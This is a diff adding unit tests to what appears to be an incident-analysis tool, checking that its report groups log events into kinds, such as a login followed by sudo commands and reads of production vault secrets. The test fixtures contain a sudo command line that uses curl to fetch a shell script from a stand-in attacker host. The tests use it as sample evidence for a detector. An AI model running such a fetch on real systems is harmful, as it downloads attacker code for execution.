@@ -152,6 +152,68 @@ class StoryTest(unittest.TestCase):
         self.assertIn("web · access", base[0])
         self.assertIn("Path traversal", base[0])
 
+    def kinds_of(self, needle):
+        """The kind lines (indented bullets) under the numbered line holding needle."""
+        out, inside = [], False
+        for ln in self.story.splitlines():
+            if re.match(r"\d+\. ", ln):
+                inside = needle in ln
+            elif inside and ln.startswith("   - "):
+                out.append(ln)
+        return out
+
+    def test_each_onset_says_what_its_events_are(self):                       # Z2
+        shell = self.kinds_of("os · shell")
+        cmd = [k for k in shell if "COMMAND=/usr/bin/curl -s http://<ip>/x<n>.sh" in k]
+        self.assertEqual(len(cmd), 1, shell)
+        self.assertIn("12 events", cmd[0])
+        self.assertIn("sudo: <key> :", cmd[0])                                # where the account sits in them
+        self.assertIn(f"http://{ATTACKER}/x0.sh", cmd[0])                     # one real example
+        self.assertTrue(any("Accepted password for <key> from <ip>" in k and "1 event" in k for k in shell), shell)
+        vault = self.kinds_of("vault · audit")
+        self.assertTrue(any("op=read path=secret/prod/db<n> user=<key>" in k and "40 events" in k for k in vault),
+                        vault)
+        self.assertNotIn(PASSWORD, self.story)
+
+    def test_kinds_in_time_order(self):                                         # Z2: the login, then the reads
+        for needle, first, then in (("vault · audit", "op=login", "op=read"), ("os · shell", "Accepted", "sudo")):
+            ks = self.kinds_of(needle)
+            self.assertLess(next(i for i, k in enumerate(ks) if first in k), next(i for i, k in enumerate(ks) if then in k))
+
+    def test_the_summary_sees_the_commands(self):                             # Z2: the content is understood
+        summ = section(self.md, "## Summary")
+        self.assertNotIn("commands", next((ln for ln in summ.splitlines() if "Not seen" in ln), ""))
+
 
 if __name__ == "__main__":
     unittest.main()
+
+
+class OldPullTest(unittest.TestCase):
+    """Z2: an investigation pulled before kinds were counted says so and shows its kept sample events instead."""
+
+    def test_an_old_pull_shows_its_samples_and_says_so(self):
+        import sqlite3
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        build_story(Path(tmp) / "src")
+        ed = Path(tmp) / "case"
+        stream_copy(Path(tmp) / "src", ed)
+        con = sqlite3.connect(ed / "mapper.db")
+        con.execute("DROP TABLE kind")
+        con.execute("DROP TABLE kind_bin")
+        con.commit()
+        con.close()
+        out = Path(tmp) / "out"
+        out.mkdir()
+        an = analyzers.discover(None)["incident"]
+        an.analyze(an.events(ed), out, {"entities_dir": str(ed)})
+        story = section((out / "incident_report.md").read_text(encoding="utf-8"), "## What happened")
+        subs, inside = [], False
+        for ln in story.splitlines():
+            if re.match(r"\d+\. ", ln):
+                inside = "os · shell" in ln
+            elif inside and ln.startswith("   - "):
+                subs.append(ln)
+        self.assertIn("not counted", subs[0])
+        self.assertTrue(any("sample event" in s and "COMMAND=/usr/bin/curl" in s for s in subs[1:]), subs)
